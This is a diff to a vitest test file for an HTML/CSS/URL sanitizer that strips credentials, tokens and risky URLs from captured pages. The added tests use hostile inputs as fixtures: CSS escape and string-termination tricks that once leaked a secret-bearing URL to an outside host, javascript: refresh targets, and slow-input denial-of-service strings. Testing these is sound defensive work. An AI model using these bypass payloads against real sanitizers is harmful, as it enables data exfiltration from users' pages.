@@ -3,6 +3,7 @@ import { describe, expect, it } from "vitest";
 import {
   type DomNode,
   encodeUtf8,
+  evidencePolicy,
   redactSecrets,
   sanitizeCss,
   sanitizeDocument,
@@ -15,7 +16,8 @@ const element = (
   children: DomNode[] = [],
 ): DomNode => ({ kind: "element", name, attributes, children });
 const text = (value: string): DomNode => ({ kind: "text", value });
-const html = (node: DomNode) => sanitizeDocument(node).html;
+const html = (node: DomNode) =>
+  sanitizeDocument(node).html.replace(evidencePolicy, "");
 
 describe("redactSecrets", () => {
   it.each([
@@ -68,6 +70,10 @@ describe("sanitizeUrl", () => {
     ["https:\\\\admin:hunter2@127.0.0.1\\x", "https:\\\\127.0.0.1\\x"],
     ["\\\\admin:hunter2@intranet/x", "\\\\intranet/x"],
     ["https:user:pw@host/p", "https:host/p"],
+    ["\u0001https://admin:hunter2@intranet/", "https://intranet/"],
+    ["ht\ttps://admin:hunter2@intranet/", "https://intranet/"],
+    ["https:/\t/admin:hunter2@intranet/", "https://intranet/"],
+    ["https://admin:p@ss-W0rd@10.0.0.1/", "https://10.0.0.1/"],
   ])("sanitizes %j", (input, expected) => {
     expect(sanitizeUrl(input)).toBe(expected);
   });
@@ -80,18 +86,18 @@ describe("sanitizeCss", () => {
         `/* secret note */ @import "https://a.example/t.css?k=1"; a { background: url( '/bg.png?token=abc' ) } b { background: url(data:image/png;base64,AAAA) } c { content: "0123456789abcdef0123456789abcdef" } /* unterminated`,
       ),
     ).toBe(
-      ` @import "https://a.example/t.css"; a { background: url("/bg.png") } b { background: url("[redacted-url]") } c { content: "[redacted]" } `,
+      `  @import "https://a.example/t.css"; a { background: url( "/bg.png" ) } b { background: url("[redacted-url]") } c { content: "[redacted]" }  `,
     );
   });
 
   it.each([
-    ["a{background:url(/x.png", "a{background:"],
-    ["a{background:url('/x.png)}", "a{background:"],
-    ['@import "/t.css', ""],
+    ["a{background:url(/x.png?k=1", 'a{background:url("/x.png")'],
+    ["a{background:url('/x.png?k=1)}", 'a{background:url(""'],
+    ['@import "/t.css?k=1', '@import ""'],
     ["@import url(/t.css?k=1);", '@import url("/t.css");'],
     ["a{b:URL( /x.png?k=1 )}", 'a{b:url("/x.png")}'],
   ])(
-    "ends the text at an unterminated target, and handles %j",
+    "reads an unterminated or unusual target as browsers do: %j",
     (input, expected) => {
       expect(sanitizeCss(input)).toBe(expected);
     },
@@ -106,7 +112,7 @@ describe("sanitizeCss", () => {
     [
       "an escaped @import",
       '@\\69mport "https://e.example/t.css?k=1";',
-      '@import "https://e.example/t.css";',
+      '@\\69mport "https://e.example/t.css";',
     ],
     [
       "image-set strings",
@@ -132,13 +138,40 @@ describe("sanitizeCss", () => {
     expect(sanitizeCss(input)).toBe(expected);
   });
 
-  it("escapes quotes in a sanitized URL and refuses targets written with escapes", () => {
-    expect(sanitizeCss('a{background:url(/a"b.png)}')).toBe(
+  it("escapes quotes in a sanitized URL and decodes escapes in its target", () => {
+    expect(sanitizeCss('a{background:url("/a\\"b.png")}')).toBe(
       'a{background:url("/a\\22 b.png")}',
     );
     expect(sanitizeCss("a{background:url(/a\\3f token=x)}")).toBe(
+      'a{background:url("/a")}',
+    );
+    // A quote inside an unquoted URL makes it invalid to browsers.
+    expect(sanitizeCss('a{background:url(/a"b.png)}')).toBe(
       'a{background:url("[redacted-url]")}',
     );
+  });
+});
+
+describe("sanitizeCss against inputs that once got past it", () => {
+  const leak = "background-image:url(http://e.example/leak?secret=1)";
+  it.each([
+    ["an escaped quote outside a string", `--a:\\";${leak};--b:"`],
+    ["a form feed ending a string", `--a:"x\f;${leak};--b:"`],
+    ["a lone carriage return ending a string", `--a:"x\r;${leak};--b:"`],
+    ["a backslash before CRLF", `--a:"x\\\r\n";${leak};--b:"`],
+    ["a letter that lowercases to two characters", `İ\\'X;${leak};--b:X`],
+    ["an escaped url function", `a{b:u\\72l(http://e.example/leak?secret=1)}`],
+    [
+      "an escaped url in a string function",
+      `a{b:\\75 rl("http://e.example/leak?secret=1")}`,
+    ],
+  ])("removes the query string after %s", (_description, input) => {
+    expect(sanitizeCss(input)).not.toContain("secret");
+  });
+
+  it("does not rebuild a comment by removing another: what follows stays a string", () => {
+    // To CSS, "*/background…--x:" is one string token; no URL is read from it.
+    expect(sanitizeCss(`//**/*"*/${leak};--x:"`)).toBe(`/ *"*/${leak};--x:"`);
   });
 });
 
@@ -287,7 +320,7 @@ describe("sanitizeDocument", () => {
         ),
       ),
     ).toBe(
-      '<head><meta name="description" content="Mail [redacted]"><meta http-equiv="refresh" content="5; url=/next"></head>',
+      '<head><meta name="description" content="Mail [redacted]"><meta http-equiv="refresh" content="5"></head>',
     );
   });
 
@@ -304,7 +337,7 @@ describe("sanitizeDocument", () => {
         ]),
       ),
     ).toBe(
-      '<a href="https://a.example/x" ping="/track" xlink:href="[redacted-url]" srcset="/a.png 1x, [redacted-url] 2x" style="background:url(&quot;/b.png&quot;)" title="contact [redacted]"></a>',
+      '<a href="https://a.example/x" ping="/track" xlink:href="[redacted-url]" srcset="/a.png 1x, [redacted-url] 2x" style="background:url(&quot;/b.png&quot;) " title="contact [redacted]"></a>',
     );
   });
 
@@ -330,7 +363,7 @@ describe("sanitizeDocument", () => {
         ),
       ),
     ).toBe(
-      "<style> a{background:url(\"/x.png\")} b::after{content:'\\3c /style>\\3c script>'}</style>",
+      "<style>  a{background:url(\"/x.png\")} b::after{content:'\\3c /style>\\3c script>'}</style>",
     );
   });
 
@@ -442,14 +475,11 @@ describe("sanitizeDocument", () => {
   });
 
   it.each([
-    [
-      "0; https://user:pw@evil.example/p?token=abc#f",
-      "0; https://evil.example/p",
-    ],
-    ["0;javascript:alert(1)", "0;[redacted-url]"],
-    ["5,URL = '/next?x=1'", "5,URL = /next"],
-    ["3", "3"],
-  ])("sanitizes the refresh target in %j", (content, expected) => {
+    ["0; https://user:pw@evil.example/p?token=abc#f", "0"],
+    ["0;javascript:alert(1)", "0"],
+    ["5,URL = '/next?x=1'", "5"],
+    [" 3", " 3"],
+  ])("keeps only the delay of the refresh %j", (content, expected) => {
     expect(
       html(
         element("META", [
@@ -457,8 +487,66 @@ describe("sanitizeDocument", () => {
           ["content", content],
         ]),
       ),
+    ).toBe(`<meta http-equiv="Refresh" content="${expected}">`);
+  });
+
+  it("writes the evidence policy first, after the doctype", () => {
+    const output = sanitizeDocument({
+      kind: "document",
+      children: [{ kind: "doctype" }, element("HTML")],
+    }).html;
+
+    expect(output).toBe(`<!DOCTYPE html>${evidencePolicy}<html></html>`);
+    expect(sanitizeDocument(element("P")).html).toBe(
+      `${evidencePolicy}<p></p>`,
+    );
+  });
+
+  it.each([
+    [
+      "fill",
+      "url(http://e.example/x.svg?secret=1#x)",
+      'url("http://e.example/x.svg")',
+    ],
+    ["filter", "URL('/f.svg?k=1#f')", 'url("/f.svg")'],
+    ["cursor", "url(/c.png?k=1), auto", 'url("/c.png"), auto'],
+    ["marker-start", "u\\72l(/m.svg?k=1)", 'url("/m.svg")'],
+  ])("sanitizes CSS in the attribute %s", (name, value, expected) => {
+    expect(html(element("rect", [[name, value]]))).toBe(
+      `<rect ${name}="${expected.replace(/"/g, "&quot;")}"></rect>`,
+    );
+  });
+
+  it("escapes & as well as < in a style element", () => {
+    expect(
+      html(
+        element("svg", [], [element("style", [], [text("a{b:u&#114;l(x)}")])]),
+      ),
+    ).toBe("<svg><style>a{b:u\\26 #114;l(x)}</style></svg>");
+  });
+
+  it("keeps the first of attributes that differ only in case", () => {
+    expect(
+      html(
+        element("INPUT", [
+          ["TYPE", "text"],
+          ["type", "submit"],
+          ["value", "typed"],
+        ]),
+      ),
+    ).toBe('<input TYPE="text">');
+  });
+
+  it("sanitizes each URL of ping and attributionsrc", () => {
+    expect(
+      html(
+        element("A", [
+          ["ping", "/p?x=1 https://admin:hunter2@10.0.0.1/x?y=2"],
+          ["attributionsrc", "https://e.example/a?k=1"],
+        ]),
+      ),
     ).toBe(
-      `<meta http-equiv="Refresh" content="${expected.replace(/'/g, "'")}">`,
+      '<a ping="/p https://10.0.0.1/x" attributionsrc="https://e.example/a"></a>',
     );
   });
 
@@ -550,12 +638,32 @@ describe("sanitization of hostile input", () => {
     ["unclosed quoted url(", "url('".repeat(size / 5)],
     ["unclosed @import", '@import "'.repeat(size / 9)],
     ["unclosed comments", "/*".repeat(size / 2)],
+    ["CSS full of escapes and quotes", "\\\"\\'".repeat(size / 4)],
     ["many closed url()", "a{b:url(x)}".repeat(size / 11)],
     ["many @import strings", '@import "x";'.repeat(size / 12)],
     ["many escapes", "\\75 ".repeat(size / 4)],
     ["deeply nested image-set", "image-set(".repeat(size / 10)],
   ])("sanitizes CSS with %s in linear time", (_description, input) => {
     expect(timed(() => sanitizeCss(input))).toBeLessThan(3_000);
+  });
+
+  it.each([
+    ["spaces", ` ${" ".repeat(size)}a@b`],
+    ["no-break spaces", `${"\u00a0".repeat(size)}a@b`],
+    ["ideographic spaces", `${"\u3000".repeat(size)}a@b`],
+    ["slashes", `https:${"/".repeat(size)}a@b`],
+  ])("sanitizes URLs led by %s in linear time", (_description, url) => {
+    expect(
+      timed(() =>
+        sanitizeDocument(
+          element("A", [
+            ["href", url],
+            ["srcset", url],
+            ["ping", url],
+          ]),
+        ),
+      ),
+    ).toBeLessThan(3_000);
   });
 
   it("sanitizes huge srcset, refresh and attribute values in linear time", () => {
